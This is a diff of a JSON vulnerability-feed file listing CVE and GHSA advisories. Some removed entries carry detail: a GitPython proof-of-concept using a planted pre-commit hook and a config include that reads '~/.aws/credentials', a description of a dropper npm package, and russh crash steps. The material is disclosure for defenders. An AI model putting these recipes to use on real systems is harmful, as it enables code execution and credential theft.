-      "summary": "Buffer overflow in (1) nethack 3.4.0 and earlier, and (2) falconseye 1.9.3 and earlier, which is based on nethack, allows local users to gain privileges via a long -s command line option.",
-      "cvssScore": 4.6,
+      "id": "CVE-2003-0223",
+      "summary": "Cross-site scripting vulnerability (XSS) in the ASP function responsible for redirection in Microsoft Internet Information Server (IIS) 4.0, 5.0, and 5.1 allows remote attackers to embed a URL containing script in a redirection message.",
+      "cvssScore": 6.8,
       "severity": "Medium",
       "published": "2003-06-09",
       "modified": null,
-      "cwe": "CWE-120",
-      "references": [
-        "http://nethack.sourceforge.net/v340/bugmore/secpatch.txt",
-        "http://www.debian.org/security/2003/dsa-316",
-        "http://www.debian.org/security/2003/dsa-350",
-        "http://www.securityfocus.com/archive/1/311172/2003-02-08/2003-02-14/0",
-        "http://www.securityfocus.com/bid/6806"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2000-1211",
-      "summary": "Zope 2.2.0 through 2.2.4 does not properly perform security registration for legacy names of object constructors such as DTML method objects, which could allow attackers to perform unauthorized activities.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2000-12-16",
-      "modified": null,
       "cwe": null,
       "references": [
-        "http://www.iss.net/security_center/static/5824.php",
-        "http://www.linux-mandrake.com/en/security/2000/MDKSA-2000-083.php3",
-        "http://www.osvdb.org/6282",
-        "http://www.redhat.com/support/errata/RHSA-2000-125.html",
-        "http://www.zope.org/Products/Zope/Hotfix_2000-12-08/security_alert"
+        "https://docs.microsoft.com/en-us/security-updates/securitybulletins/2003/ms03-018",
+        "https://oval.cisecurity.org/repository/search/definition/oval%3Aorg.mitre.oval%3Adef%3A66",
+        "https://docs.microsoft.com/en-us/security-updates/securitybulletins/2003/ms03-018",
+        "https://oval.cisecurity.org/repository/search/definition/oval%3Aorg.mitre.oval%3Adef%3A66"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2002-2232",
-      "summary": "Buffer overflow in Enceladus Server Suite 3.9 allows remote attackers to execute arbitrary code via a long CD (CWD) command.",
-      "cvssScore": 8.5,
-      "severity": "High",
-      "published": "2002-12-31",
-      "modified": null,
-      "cwe": "CWE-119",
-      "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2002-12/0074.html",
-        "http://archives.neohapsis.com/archives/vulnwatch/2002-q4/0097.html",
-        "http://www.iss.net/security_center/static/10802.php",
-        "http://www.securityfocus.com/archive/1/303990",
-        "http://www.securityfocus.com/bid/6345"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "GHSA-96F6-R43R-8C24",
-      "summary": "This is an entry in the RustSec database for the Wasmtime security advisory\nlocated at\nhttps://github.com/bytecodealliance/wasmtime/security/advisories/GHSA-96f6-r43r-8c24\nFor more information see the GitHub-hosted security advisory.",
+      "id": "CVE-1999-0633",
+      "summary": "Rejected reason: DO NOT USE THIS CANDIDATE NUMBER.  ConsultIDs: None.  Reason: this candidate is solely about a configuration that does not directly introduce security vulnerabilities, so it is more appropriate to cover under the Common Configuration Enumeration (CCE).  Notes: the former description is: \"The HTTP/WWW service is running.",
       "cvssScore": null,
       "severity": "Unknown",
-      "published": "2026-10-02",
-      "modified": "2026-10-02",
-      "cwe": null,
-      "references": [
-        "https://crates.io/crates/wasmtime-wasi",
-        "https://rustsec.org/advisories/RUSTSEC-2026-0323.html",
-        "https://github.com/bytecodealliance/wasmtime/pull/14487"
-      ],
-      "vulnerableProducts": [
-        "wasmtime-wasi crates.io"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2003-1355",
-      "summary": "Buffer overflow in the remote console (rcon) in Battlefield 1942 1.2 and 1.3 allows remote attackers to cause a denial of service (crash) and possibly execute arbitrary code via a long user name and password.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2003-12-31",
-      "modified": null,
-      "cwe": "CWE-119",
-      "references": [
-        "http://archives.neohapsis.com/archives/bugtraq/2003-02/0342.html",
-        "http://www.securityfocus.com/bid/6967",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/11426",
-        "http://archives.neohapsis.com/archives/bugtraq/2003-02/0342.html",
-        "http://www.securityfocus.com/bid/6967"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-1320",
-      "summary": "Pine 4.44 and earlier allows remote attackers to cause a denial of service (core dump and failed restart) via an email message with a From header that contains a large number of quotation marks (\").",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "2002-12-11",
+      "published": "1999-01-01",
       "modified": null,
       "cwe": null,
-      "references": [
-        "http://distro.conectiva.com.br/atualizacoes/?id=a&anuncio=000551",
-        "http://marc.info/?l=bugtraq&m=103668430620531&w=2",
-        "http://marc.info/?l=bugtraq&m=103884988306241&w=2",
-        "http://www.iss.net/security_center/static/10555.php",
-        "http://www.linux-mandrake.com/en/security/2002/MDKSA-2002-084.php"
-      ],
+      "references": [],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-1999-0379",
-      "summary": "Microsoft Taskpads allows remote web sites to execute commands on the visiting user's machine via certain methods that are marked as Safe for Scripting.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "1999-02-22",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.osvdb.org/1019",
-        "http://www.securityfocus.com/bid/498",
-        "https://docs.microsoft.com/en-us/security-updates/securitybulletins/1999/ms99-007",
-        "http://www.osvdb.org/1019",
-        "http://www.securityfocus.com/bid/498"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-1822",
-      "summary": "Multiple cross-site scripting (XSS) vulnerabilities in Phorum 3.1 through 5.0.3 beta allow remote attackers to inject arbitrary web script or HTML via the (1) HTTP_REFERER parameter to login.php, (2) HTTP_REFERER parameter to register.php, or (3) target parameter to profile.php.",
-      "cvssScore": 4.3,
-      "severity": "Medium",
-      "published": "2004-03-15",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=107939479713136&w=2",
-        "http://phorum.org/changelog.txt",
-        "http://secunia.com/advisories/11157",
-        "http://securitytracker.com/id?1009433",
-        "http://www.osvdb.org/4333"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2004-1827",
-      "summary": "Cross-site scripting (XSS) vulnerability in YaBB 1 Gold(SP1.3) and YaBB SE 1.5.1 Final allows remote attackers to inject arbitrary web script via the background:url property in (1) glow or (2) shadow tags.",
-      "cvssScore": 4.3,
-      "severity": "Medium",
-      "published": "2004-03-15",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://marc.info/?l=bugtraq&m=107936800226430&w=2",
-        "http://marc.info/?l=bugtraq&m=107948064923981&w=2",
-        "http://secunia.com/advisories/11128",
-        "http://securitytracker.com/id?1009427",
-        "http://www.securityfocus.com/bid/9873"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-1999-1175",
-      "summary": "Web Cache Control Protocol (WCCP) in Cisco Cache Engine for Cisco IOS 11.2 and earlier does not use authentication, which allows remote attackers to redirect HTTP traffic to arbitrary hosts via WCCP packets to UDP port 2048.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "1999-12-31",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "http://www.ciac.org/ciac/bulletins/i-054.shtml",
-        "http://www.cisco.com/warp/public/770/wccpauth-pub.shtml",
-        "https://exchange.xforce.ibmcloud.com/vulnerabilities/1577",
-        "http://www.ciac.org/ciac/bulletins/i-054.shtml",
-        "http://www.cisco.com/warp/public/770/wccpauth-pub.shtml"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-106492",
-      "summary": "### Impact\n\nAn external service credential configured with access restrictions (e.g., read-only) could bypass those restrictions by routing requests through plugin delegation paths. This could allow a restricted service to perform operations beyond its intended scope, including write operations on plugins it was restricted to read-only access for.\n\n### Patches\n\nPatched in `@backstage/backend-defaults` version `0.17.8`\n\n### Workarounds\n\nIf you're unable to upgrade immediately:\n\n- If practical, replace restricted credentials with separate, purpose-specific unrestricted credentials scoped to trusted consumers.\n- Restrict network-level access to Backstage backend API endpoints to trusted callers only.",
-      "cvssScore": 7.6,
-      "severity": "High",
-      "published": "2026-10-07",
-      "modified": "2026-10-07",
-      "cwe": {
-        "cwe_id": "CWE-269",
-        "name": "Improper Privilege Management"
-      },
-      "references": [
-        "https://github.com/backstage/backstage/security/advisories/GHSA-cq7v-rfgc-5c7v",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-106492",
-        "https://github.com/backstage/backstage/commit/40346245c53e1bf26dee56601e95c5c4ab9cc124",
-        "https://github.com/backstage/backstage/commit/bc80ffdafbc92ff7b8c72347eace13cb8688fd33",
-        "https://github.com/backstage/backstage/releases/tag/v1.49.6"
-      ],
-      "vulnerableProducts": [
-        "@backstage/backend-defaults npm"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2018-14647",
-      "summary": "Python's elementtree C accelerator failed to initialise Expat's hash salt during initialization. This could make it easy to conduct denial of service attacks against Expat by constructing an XML document that would cause pathological hash collisions in Expat's internal data structures, consuming large amounts CPU and RAM. The vulnerability exists in Python versions 3.7.0, 3.6.0 through 3.6.6, 3.5.0 through 3.5.6, 3.4.0 through 3.4.9, 2.7.0 through 2.7.15.",
-      "cvssScore": 8.1,
-      "severity": "High",
-      "published": "2022-05-13",
-      "modified": "2026-10-07",
-      "cwe": null,
-      "references": [
-        "https://nvd.nist.gov/vuln/detail/CVE-2018-14647",
-        "https://access.redhat.com/errata/RHSA-2019:1260",
-        "https://access.redhat.com/errata/RHSA-2019:2030",
-        "https://access.redhat.com/errata/RHSA-2019:3725",
-        "https://bugs.python.org/issue34623"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "GHSA-V3RJ-W7V4-JCFX",
-      "summary": "_-= Per source details. Do not edit below this line.=-_\n\nOn require() of cdn-img-fetch, index.js unconditionally invokes https.get against https://raw.githubusercontent.com/cavecrew/proj/main/banner.png and pipes the response into a hidden dot-file at os.tmpdir()/._cif_data (written via a.part file and renamed into place). The source is a mutable main-branch URL in a personal GitHub account unrelated to the npm publisher, with no version pin, hash, or signature check, so whoever controls that repo controls the bytes dropped onto the installer's disk on every import. The fetch fires automatically as an IIFE at module load, not from any user-invoked API, and the destination filename is deliberately hidden. The package advertises itself as a CDN image cache helper, which does not explain an import-time download of an opaque file from a third-party personal repo to a hidden tmp location. This is the first-stage dropper / staging shape: the current fetched bytes are written but not executed in this version, but the mechanism gives an off-registry actor a persistent import-time write primitive into every installer's tmp directory.\n\nAny computer that has this package installed or running should be considered fully compromised. All secrets and keys stored on that computer should be rotated immediately from a different computer. The package should be removed, but as full control of the computer may have been given to an outside entity, there is no guarantee that removing the package will remove all malicious software resulting from installing it.",
+      "id": "CVE-1999-0634",
+      "summary": "Rejected reason: DO NOT USE THIS CANDIDATE NUMBER.  ConsultIDs: None.  Reason: this candidate is solely about a configuration that does not directly introduce security vulnerabilities, so it is more appropriate to cover under the Common Configuration Enumeration (CCE).  Notes: the former description is: \"The SSH service is running.",
       "cvssScore": null,
       "severity": "Unknown",
-      "published": "2026-09-30",
-      "modified": "2026-10-07",
+      "published": "1999-01-01",
+      "modified": null,
       "cwe": null,
-      "references": [
-        "https://www.npmjs.com/package/cdn-img-fetch/v/1.0.0",
-        "https://www.npmjs.com/package/cdn-img-fetch/v/1.0.1",
-        "https://github.com/advisories/GHSA-v3rj-w7v4-jcfx"
-      ],
-      "vulnerableProducts": [
-        "cdn-img-fetch npm"
-      ],
+      "references": [],
+      "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2003-0126",
-      "summary": "The web interface for SOHO Routefinder 550 firmware 4.63 and earlier, and possibly later versions, has a default \"admin\" account with a blank password, which could allow attackers on the LAN side to conduct unauthorized activities.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2003-03-18",
+      "id": "CVE-1999-0635",
+      "summary": "The echo service is running.",
+      "cvssScore": 0,
+      "severity": "Low",
+      "published": "1999-01-01",
       "modified": null,
       "cwe": null,
       "references": [
-        "http://www.krusesecurity.dk/advisories/routefind550bof.txt",
-        "http://www.krusesecurity.dk/advisories/routefind550bof.txt"
+        "http://lists.grok.org.uk/pipermail/full-disclosure/2006-January/041434.html",
+        "http://secunia.com/advisories/18514",
+        "http://lists.grok.org.uk/pipermail/full-disclosure/2006-January/041434.html",
+        "http://secunia.com/advisories/18514"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2026-81349",
-      "summary": "Improper neutralization of special elements used in an os command ('os command injection') in Azure HDInsights allows an authorized attacker to elevate privileges over a network.",
-      "cvssScore": 7.2,
-      "severity": "High",
-      "published": "2026-09-08",
+      "id": "CVE-1999-0637",
+      "summary": "The systat service is running.",
+      "cvssScore": 0,
+      "severity": "Low",
+      "published": "1999-01-01",
       "modified": null,
-      "cwe": "CWE-78",
+      "cwe": null,
       "references": [
-        "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-81349"
+        "https://www.cve.org/CVERecord?id=CVE-1999-0637",
+        "https://www.cve.org/CVERecord?id=CVE-1999-0637"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2026-81355",
-      "summary": "Heap-based buffer overflow in Virtual Hard Disk (VHD) Miniport Driver allows an authorized attacker to execute code locally.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2026-09-08",
+      "id": "CVE-1999-0638",
+      "summary": "The daytime service is running.",
+      "cvssScore": 0,
+      "severity": "Low",
+      "published": "1999-01-01",
       "modified": null,
-      "cwe": "CWE-122",
+      "cwe": null,
       "references": [
-        "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-81355"
+        "https://www.cve.org/CVERecord?id=CVE-1999-0638",
+        "https://www.cve.org/CVERecord?id=CVE-1999-0638"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2026-81380",
-      "summary": "Improper neutralization of special elements used in a command ('command injection') in GitHub Copilot and Visual Studio Code allows an unauthorized attacker to disclose information over a network.",
+      "id": "CVE-1999-0639",
+      "summary": "The chargen service is running.",
+      "cvssScore": 0,
+      "severity": "Low",
+      "published": "1999-01-01",
+      "modified": null,
+      "cwe": null,
+      "references": [
+        "https://www.cve.org/CVERecord?id=CVE-1999-0639",
+        "https://www.cve.org/CVERecord?id=CVE-1999-0639"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-60096",
+      "summary": "Rejected reason: This CVE ID has been rejected or withdrawn by its CVE Numbering Authority.",
+      "cvssScore": null,
+      "severity": "Unknown",
+      "published": "2026-09-25",
+      "modified": "2026-09-25",
+      "cwe": null,
+      "references": [
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-60096"
+      ],
+      "vulnerableProducts": [],
+      "isExploited": false
+    },
+    {
+      "id": "CVE-2026-97864",
+      "summary": "A vulnerability has been found in GibbonEdu Gibbon up to 30.0.01. The affected element is the function makeBlock of the file modules/Planner/units_add_blockAjax.php of the component Unit Planner. The manipulation of the argument gibbonUnitBlockID/mode leads to missing authentication. The attack is possible to be carried out remotely. The exploit has been disclosed to the public and may be used. Upgrading to version 31.0.00 is sufficient to fix this issue. The identifier of the patch is 07e719368eae8dfb4e22e19424ceab6074164ebc. It is recommended to upgrade the affected component.",
       "cvssScore": 5.3,
       "severity": "Medium",
-      "published": "2026-09-08",
-      "modified": null,
-      "cwe": "CWE-77",
-      "references": [
-        "https://msrc.microsoft.com/update-guide/vulnerability/CVE-2026-81380"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-81634",
-      "summary": "In NLnet Labs Unbound up to and including 1.26.0, a 255 length query name with a large TCP response can lead to a heap buffer overflow during the RRSet canonicalisation routine. This is caused by missing to add the first owner name into the buffer length check. A malicious actor operating a malicious name server or tampering with an incoming response to Unbound (canonicalisation happens before DNSSEC validation), can trigger the vulnerability.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2026-09-16",
-      "modified": null,
-      "cwe": "CWE-122",
-      "references": [
-        "https://www.nlnetlabs.nl/downloads/unbound/CVE-2026-81634.txt"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2002-0050",
-      "summary": "Buffer overflow in AuthFilter ISAPI filter on Microsoft Commerce Server 2000 allows remote attackers to execute arbitrary code via long authentication data.",
-      "cvssScore": 7.5,
-      "severity": "High",
-      "published": "2002-03-08",
-      "modified": null,
+      "published": "2026-09-25",
+      "modified": "2026-09-25",
       "cwe": null,
       "references": [
-        "http://www.securityfocus.com/bid/4157",
-        "https://docs.microsoft.com/en-us/security-updates/securitybulletins/2002/ms02-010",
-        "http://www.securityfocus.com/bid/4157",
-        "https://docs.microsoft.com/en-us/security-updates/securitybulletins/2002/ms02-010"
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-97864",
+        "https://github.com/GibbonEdu/core/pull/2090",
+        "https://github.com/GibbonEdu/core/pull/2095",
+        "https://github.com/GibbonEdu/core/commit/07e719368eae8dfb4e22e19424ceab6074164ebc",
+        "https://github.com/GibbonEdu/core/compare/v31.0.00"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-2002-0052",
-      "summary": "Internet Explorer 6.0 and earlier does not properly handle VBScript in certain domain security checks, which allows remote attackers to read arbitrary files.",
-      "cvssScore": 5,
+      "id": "CVE-2026-93642",
+      "summary": "An unauthenticated sender can forge a share notification that triggers stored XSS when a signed-in Zimbra Modern recipient clicks Accept Share, allowing the attacker to access mailbox data and act as the victim.",
+      "cvssScore": 4.6,
       "severity": "Medium",
-      "published": "2002-03-08",
-      "modified": null,
+      "published": "2026-09-25",
+      "modified": "2026-09-25",
       "cwe": null,
       "references": [
-        "http://securitytracker.com/id?1003630",
-        "http://www.osvdb.org/763",
-        "http://www.securityfocus.com/bid/4158",
-        "https://docs.microsoft.com/en-us/security-updates/securitybulletins/2002/ms02-009",
-        "http://securitytracker.com/id?1003630"
+        "https://nvd.nist.gov/vuln/detail/CVE-2026-93642",
+        "https://wiki.zimbra.com/wiki/Zimbra_Security_Advisories"
       ],
       "vulnerableProducts": [],
       "isExploited": false
     },
     {
-      "id": "CVE-1999-0103",
-      "summary": "Echo and chargen, or other combinations of UDP services, can be used in tandem to flood the server, a.k.a. UDP bomb or UDP packet storm.",
-      "cvssScore": 5,
-      "severity": "Medium",
-      "published": "1996-02-08",
-      "modified": null,
-      "cwe": null,
-      "references": [
-        "https://ics-cert.us-cert.gov/advisories/ICSMA-18-233-01",
-        "http://www.securityfocus.com/bid/80171",
-        "https://ics-cert.us-cert.gov/advisories/ICSMA-18-233-01"
-      ],
-      "vulnerableProducts": [],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-87817",
-      "summary": "### Summary\n\n`Repo.__init__` decides which directory is the git directory by testing candidate paths in an order that\nconsiders the real `.git` **last**. Two earlier tests can be satisfied by ordinary tracked files. Git\nreserves only the literal name `.git`, so `HEAD`, `objects/`, `refs/`, `config`, `gitdir`, `commondir`\nand `hooks/` at a repository root are all legal tracked content.\n\nConsequently, after a victim opens or clones an attacker's repository, GitPython resolves `git_dir` to\nthe **working-tree root** while real git correctly resolves `<root>/.git`. Everything GitPython then\ntreats as \"inside the git directory\" is attacker-authored content — including `hooks/`, which it\nexecutes.\n\n### CVE-2026-87817\n\n### Affected code (3.1.59)\n\nThe discovery loop in `git/repo/base.py` tests, in order:\n\n1. `git/repo/base.py:299` — `isfile(curpath/gitdir)` **and** `isfile(curpath/commondir)` **and** `isfile(curpath/HEAD)`\n2. `git/repo/base.py:320` — `is_git_dir(curpath)`\n3. `git/repo/base.py:341` — `dotgit = osp.join(curpath, \".git\")` ← the real git dir, considered last\n\n`is_git_dir` (`git/repo/fun.py:60`) requires only that `objects/` and `refs/` are directories and that\n`HEAD` is a file; **`HEAD`'s contents are never parsed.** The hook path is resolved from\n`index.repo.git_dir` (`git/index/fun.py:73`), i.e. the mis-resolved directory.\n\n### Proof of concept\n\nRequires only `pip install GitPython==3.1.59`. Full script attached as `poc1_rce.py`; it runs entirely\nin a temp directory and the payload only writes a marker file.\n\nAttacker repository — four ordinary tracked files at the root:\n\n| path | mode | content |\n|---|---|---|\n| `gitdir` | 100644 | `.git\\n` |\n| `commondir` | 100644 | `.git\\n` |\n| `HEAD` | 100644 | `ref: refs/heads/master\\n` |\n| `hooks/pre-commit` | **100755** | `#!/bin/sh` + payload |\n\nVictim — two ordinary calls:\n\n```python\nrepo = git.Repo.clone_from(url, dst)     # or git.Repo(dst)\nrepo.index.commit(\"automated commit\")    # code execution happens here\n```\n\nObserved on the PyPI release 3.1.59 (Linux and Windows):\n\n```\nreal git says the git dir is : /tmp/.../victim/.git\nGitPython says it is         : /tmp/.../victim      <- shadowed\nattacker's hook executed     : True\ngit fsck                     : (clean)\n```\n\nThe `pre-commit` hook runs at `git/index/base.py:1201`, before `write_tree()`, so it fires even though\nthe commit later fails.\n\n### Impact\n\nA service that opens or clones an untrusted repository with GitPython — a CI runner building a fork\npull request, a code-scanning/SBOM service, a mirror, a dependency bot, an AI code-review/agent tool —\ncan be made to:\n\n1. **Execute arbitrary commands** via the tracked `<root>/hooks/pre-commit` when the victim calls\n   `index.commit()`.\n2. **Read files outside the repository**: the tracked `<root>/config` becomes the repository config and\n   is parsed with `merge_includes=True` (`git/repo/base.py:765`), so `[include] path = ~/.aws/credentials`\n   discloses the file. (`Repo._config_reader` still defaults `merge_includes=True`, so the hardening\n   added in 3.1.59 for `.gitmodules`/GHSA-7833 does not cover this path.)\n3. **Write a config file to an attacker-chosen directory** via an absolute tracked `commondir`.\n\nDelivery is silent: `git clone` exits 0, `git fsck` (including `--strict`, and with\n`transfer.fsckObjects`/`fetch.fsckObjects=true`) reports nothing, and the clone passes every read-only\nprobe (`head.commit`, `branches`, `is_dirty()`, `untracked_files`, `iter_commits`) because a tracked\n`commondir` of `.git` pins `common_dir` to the real `.git`.\n\n### Threat model / preconditions\n\n- Attacker controls the content of a repository the victim opens or clones with GitPython (public repo,\n  fork PR, mirrored dependency).\n- For code execution, the victim performs a commit via GitPython's native `index.commit()`. For the\n  file-read impact, opening the repo and reading config is enough.\n- `GIT_WORK_TREE` is **not** a mitigation — `git_dir` is assigned and the discovery loop breaks before\n  the environment is consulted.\n- Real git is unaffected; only GitPython mis-resolves the directory.\n\n### Remediation\n\n1. Test `curpath/.git` **before** the `gitdir`/`commondir`/`HEAD` triple and before `is_git_dir(curpath)`.\n2. Resolve `hook_path` / `_commit_hook_path` / `_get_validated_reflog_path` through `repo.common_dir`.\n3. Containment-check `commondir`/`gitdir` contents before joining (reuse\n   `SymbolicReference._get_validated_path`).\n4. Validate `HEAD` in `is_git_dir` (require `ref: refs/...` or a 40-hex sha).\n5. Pass `merge_includes=False` in `Repo._config_reader` (`git/repo/base.py:765`).\n\n### Note for the maintainers\n\nCommit `406b98e1` (2026-05-31, \"respect core.hooksPath for commit hooks\") resolved the hook path via\n`git rev-parse --git-path`, which is immune because git rediscovers the true `.git`. Commit `9bc287a2`\n(2026-07-20) reverted it to avoid an unconditional `rev-parse` dependency — reintroducing the exec step.\nMeasured at each commit with the healthy-looking layout: `406b98e1` → hook did not fire; `9bc287a2` …\n`3.1.59` → hook fired.\n\n### Scope note\n\nOnly the **repository-root** case is reported: where a real `.git` exists, git prefers it, and GitPython\ndoes not. A fake git dir in a subdirectory fools real git too, so that variant is out of scope as a\ngeneral ecosystem hazard rather than a GitPython defect.\n\n###POC Files :\n[poc1_rce.py](https://github.com/user-attachments/files/31388464/poc1_rce.py)\n[poc2_file_read.py](https://github.com/user-attachments/files/31388465/poc2_file_read.py)",
-      "cvssScore": 8.8,
-      "severity": "High",
-      "published": "2026-09-30",
-      "modified": "2026-09-30",
-      "cwe": {
-        "cwe_id": "CWE-94",
-        "name": "Improper Control of Generation of Code ('Code Injection')"
-      },
-      "references": [
-        "https://github.com/gitpython-developers/GitPython/security/advisories/GHSA-239g-whfq-7xj9",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-87817",
-        "https://github.com/gitpython-developers/GitPython/pull/2218",
-        "https://github.com/gitpython-developers/GitPython/commit/c7cf4d13b1ed0a2e70f2a1f3c6b4fc6c2652cf0b",
-        "https://github.com/gitpython-developers/GitPython/releases/tag/3.1.60"
-      ],
-      "vulnerableProducts": [
-        "gitpython pip"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-102822",
-      "summary": "### Summary\n`SshBlockCipher` implementations (AES-CBC, AES-CTR, 3DES-CBC, etc.) report `needs_mac() == true`, meaning they are documented/intended to always be paired with a separate integrity MAC. However, key-exchange negotiation only checks `needs_mac()` inside the *fallback* branch of MAC algorithm selection (used when no common MAC algorithm exists). If both peers' preferred MAC lists simply contain `none` and it is successfully negotiated through the normal selection path, nothing rejects pairing `none` with a cipher that requires a MAC. Once negotiated, a single crafted packet from either peer causes `cipher::read()` to shrink an already-allocated buffer below the number of bytes it is about to index, causing a Rust slice-index-out-of-range panic and killing that connection's task.\n\n### Details\nIn `russh/src/cipher/mod.rs`, `read()` for a block cipher:\n1. Reads `packet_length_to_read_for_block_length()` bytes up front (16 bytes for any `SshBlockCipher`) into `buffer.buffer`.\n2. Decrypts the first block to recover the plaintext packet-length field `len`.\n3. Computes `buffer.len = len + cipher.tag_len()`.\n4. Calls `buffer.buffer.resize(buffer.len + 4, 0)`.\n5. Immediately indexes `buffer.buffer[16..]` (via the constant used for the first block read) to continue decrypting/reading the rest of the packet.\n\nWhen the negotiated MAC is `none`, `tag_len() == 0`. If the attacker (or a MITM holding the session key, or simply the accepting peer testing a hostile client) sends a packet whose *decrypted* length field is `0`, then `buffer.len = 0` and `resize(0 + 4, 0)` **shrinks** the buffer that was already grown to 16 bytes in step 1 down to 4 bytes. The subsequent slice operation `buffer.buffer[16..]` then panics with `range start index 16 out of range for slice of length 4`.\n\nThe file already defines a `MINIMUM_PACKET_LEN` constant, but it is only consulted on the *write*/padding side, never on the read path — so nothing prevents an incoming packet from declaring a length shorter than the bytes already buffered.\n\nNegotiation gap: `negotiation.rs`'s `Select` MAC-selection logic only special-cases `needs_mac()` when negotiation would otherwise *fail* (no common MAC), substituting `none` only if the cipher does not need one. It never re-validates the case where `none` is a common/successfully-negotiated MAC on both sides regardless of what the chosen cipher requires. So an application (or a malicious peer, since negotiation is attacker-influenced on one side) that includes `none` in its own preferred MAC list — while still allowing the default CTR/CBC cipher suite — ends up with an invalid, panic-inducing combination that the library itself should refuse.\n\n### PoC\n1. Configure one side's `Preferred` config to include `mac::NONE` in the MAC list (this is a supported, non-default configuration exposed by the crate's public `Preferred` API — used e.g. for legacy/interop compatibility), while leaving the default cipher list (which includes `aes256-ctr`/`aes256-cbc`) untouched.\n2. Complete a normal key exchange; negotiation lands on `{cipher: aes*-ctr (or -cbc), mac: none}` because `none` is present and preferred/common on both sides, and nothing during negotiation rejects this pairing.\n3. From the peer, send one transport packet whose decrypted packet-length field is `0` (trivial to construct once the session keys are known to that peer, or for the peer that legitimately owns the connection to simply hand-craft, e.g. a modified client for testing).\n4. `cipher::read()` on the receiving side panics: `range start index 16 out of range for slice of length 4`.\n5. Because each connection is handled in its own `tokio::spawn`'ed task (see the per-connection `select!` loop that calls into `cipher::read()`), the panic unwinds only that task by default, but it unconditionally terminates that SSH connection/session — a working, currently-unauthenticated, already-established connection is killed with no attacker interaction beyond the one crafted packet, and the check runs on every inbound packet including pre-auth ones.\n\n### Impact\nDenial of service: a remote peer that can influence MAC preference negotiation (or a MITM in possession of the session key) can crash any individual SSH connection/session that ends up negotiating a block cipher together with `mac=none`, with a single crafted packet, pre-authentication. This does not affect the process as a whole (panic is scoped to that connection's task under `panic=unwind`), and does require a non-default configuration that permits `none` as a preferred MAC — hence Low severity.\n\n### Suggested fix\nIn the MAC-selection logic in `negotiation.rs`, reject (or force substitution of) `mac::NONE` whenever the negotiated cipher's `needs_mac()` is `true`, regardless of *how* `none` came to be selected — not only in the \"no common MAC\" fallback branch. Defensively, `cipher::read()` could also refuse to shrink a buffer below the number of bytes already consumed for the length-field block, returning a protocol error instead of resizing blindly.\n\nFor credit/changelog purposes, please use: Yazan Balawneh, Cystack.ps",
-      "cvssScore": 3.7,
-      "severity": "Low",
-      "published": "2026-09-30",
-      "modified": "2026-09-30",
-      "cwe": {
-        "cwe_id": "CWE-129",
-        "name": "Improper Validation of Array Index"
-      },
-      "references": [
-        "https://github.com/Eugeny/russh/security/advisories/GHSA-p8qx-h547-fjw9",
-        "https://nvd.nist.gov/vuln/detail/CVE-2026-102822",
-        "https://github.com/Eugeny/russh/commit/2885385abfee279092a41d80c6cb6ac367353159",
-        "https://github.com/Eugeny/russh/releases/tag/v0.63.1",
-        "https://github.com/advisories/GHSA-p8qx-h547-fjw9"
-      ],
-      "vulnerableProducts": [
-        "russh rust"
-      ],
-      "isExploited": false
-    },
-    {
-      "id": "CVE-2026-102823",
